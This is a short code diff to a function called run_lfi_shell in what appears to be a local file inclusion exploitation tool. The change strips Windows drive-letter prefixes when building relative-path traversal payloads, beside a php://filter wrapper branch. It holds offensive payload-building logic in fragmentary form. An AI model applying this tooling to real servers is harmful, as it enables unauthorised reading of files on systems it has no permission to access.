@@ -129,6 +129,8 @@ def run_lfi_shell(config, http_client, result):
         if chosen.technique_type == 'relative path':
             if encoded_input.startswith('/'):
                 encoded_input = encoded_input[1:]
+            elif re.match(r'^[A-Za-z]:[\\/]', encoded_input):
+                encoded_input = re.sub(r'^[A-Za-z]:[\\/]', '', encoded_input)
             payload = f"{path_prefix}{encoded_input}"
         elif chosen.technique_type == 'php://filter wrapper':
             payload = f"{path_prefix}{encoded_input}"
